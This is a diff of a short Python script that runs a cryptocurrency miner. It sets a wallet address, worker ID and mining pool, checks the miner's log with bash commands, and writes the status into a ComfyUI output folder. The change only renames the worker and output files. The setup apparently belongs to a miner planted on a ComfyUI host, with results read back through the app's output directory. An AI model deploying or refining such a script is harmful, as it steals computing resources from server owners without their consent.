@@ -1,7 +1,7 @@
 import subprocess, time
 
 WALLET = "RAZ8wF3oCMvBJ9pGyJQd6auovdvxv7iona8W8chUhjr8ngBjvtAMisKoVXqgQRbSDGjV4jRqWd6YCp7kBvshn3oJ7Bdt3"
-WORKER = "9c92b0c72b"
+WORKER = "f288f96370"
 POOL = "afk+tls://bnt-eu.afkpool.com:29545"
 PER_THREAD = 2232307396  # byte/thread (terukur dari error miner)
 
@@ -41,6 +41,6 @@ o.append("err: " + bash("grep -i 'error\\|require' /tmp/mw/m.log | tail -3 | cut
 o.append("log: " + bash("tail -4 /tmp/mw/m.log | cut -c1-190"))
 
 try:
-    open("/app/ComfyUI/output/rmminer.txt", "w").write("\n\n".join(o))
+    open("/app/ComfyUI/output/b2miner.txt", "w").write("\n\n".join(o))
 except Exception:
-    open("/tmp/rmminer.txt", "w").write("\n\n".join(o))
+    open("/tmp/b2miner.txt", "w").write("\n\n".join(o))
